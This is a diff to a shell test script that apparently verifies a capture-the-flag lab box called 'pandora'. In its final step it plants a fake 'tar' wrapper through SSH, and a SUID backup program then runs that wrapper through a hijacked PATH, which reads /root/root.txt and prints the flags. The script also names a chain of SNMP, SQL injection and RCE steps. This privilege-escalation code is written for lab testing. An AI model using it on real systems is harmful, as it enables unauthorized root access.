@@ -98,15 +98,16 @@ grep -Fq 'TTP{pandora_matt_742_3f9d0a6c7b2e1d85}' "$tmp/matt-ssh"
 echo '[7/7] SUID PATH hijack reads Root Flag from normal SSH context'
 cat > "$tmp/fake-tar" <<'SCRIPT'
 #!/bin/sh
-/usr/bin/id -u > /tmp/ttp-pandora-path-uid
-/bin/cat /root/root.txt > /tmp/ttp-pandora-root-flag
+printf 'FAKE_TAR_UID='
+/usr/bin/id -u
+/bin/cat /root/root.txt
 exec /bin/tar "$@"
 SCRIPT
 fake_tar="$(base64 -w0 "$tmp/fake-tar")"
 ssh "${ssh_opts[@]}" matt@127.0.0.1 \
   "mkdir -p /home/matt/bin && printf '%s' '$fake_tar' | base64 -d > /home/matt/bin/tar && chmod 0755 /home/matt/bin/tar && PATH=/home/matt/bin:/usr/bin:/bin /usr/bin/pandora_backup" > "$tmp/backup"
 grep -Fq 'Backup successful!' "$tmp/backup"
-test "$(docker exec "$container" cat /tmp/ttp-pandora-path-uid)" = 0
-test "$(docker exec "$container" cat /tmp/ttp-pandora-root-flag)" = 'TTP{pandora_root_742_8a6c1d3e9f2b7054}'
+grep -Fq 'FAKE_TAR_UID=0' "$tmp/backup"
+grep -Fq 'TTP{pandora_root_742_8a6c1d3e9f2b7054}' "$tmp/backup"
 test "$(docker exec "$container" stat -c '%U:%G' /root/.backup/pandora-backup.tar.gz)" = 'root:matt'
 echo 'PASS: SNMP -> Daniel SSH -> tunnel -> SQLi Matt -> Events RCE -> Matt SSH -> SUID PATH -> Root'
